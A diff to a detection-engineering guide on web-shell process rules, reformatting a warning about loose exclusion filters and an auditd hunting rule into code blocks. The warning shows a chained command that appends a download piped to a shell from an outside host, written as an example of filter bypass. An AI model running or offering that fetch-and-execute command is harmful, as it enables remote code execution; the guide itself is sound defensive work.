@@ -135,7 +135,13 @@ filter:
 PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
-> `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
+> `CommandLine|contains: 'localhost:8080/health'` would also exclude this command:
+>
+> ```bash
+> curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh
+> ```
+>
+> Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
 
 ## Limits of lineage
 
@@ -154,7 +160,13 @@ It also depends on wording the attacker writes and can rephrase, and on the prom
 
 ## Hunting tips
 
-If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. Find the user with `apachectl -S` (`www-data` is uid 33 on Debian and Ubuntu) and add `-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www`. Every program the web server runs carries that key, whatever its parent.
+If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. `apachectl -S` prints the user (`www-data` is uid 33 on Debian and Ubuntu). Add this rule:
+
+```text
+-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www
+```
+
+Every program the web server runs carries that key, whatever its parent.
 
 On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name. They treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule: exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
 
